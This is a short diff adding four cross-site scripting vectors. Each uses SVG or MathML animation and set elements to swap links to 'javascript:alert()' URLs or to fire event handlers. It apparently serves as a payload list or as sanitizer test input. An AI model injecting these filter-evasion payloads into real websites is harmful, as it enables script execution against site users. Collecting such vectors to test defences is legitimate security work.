@@ -1,0 +1,4 @@
+<svg><g><a id=l><text>open</text><animate attributeName="href" dur="1s" fill="freeze" from="#" to="javascript:alert(1)"></animate></a></g></svg>
+<svg><a><rect width=9 height=9 /><set to="javascript:alert(2)" attributeName="xlink:href" /></a></svg>
+<svg><circle r=3><animateMotion path="M0 0" onend=alert(3) dur=2s /><animateTransform type=scale onrepeat=alert(4) dur=2s /><animateColor to=red onend=alert(5) dur=2s /></circle></svg>
+<math><mrow href="#"><set to="javascript:alert(6)" attributeName="href" href="javascript:alert(7)"></set><mi>b</mi></mrow></math>
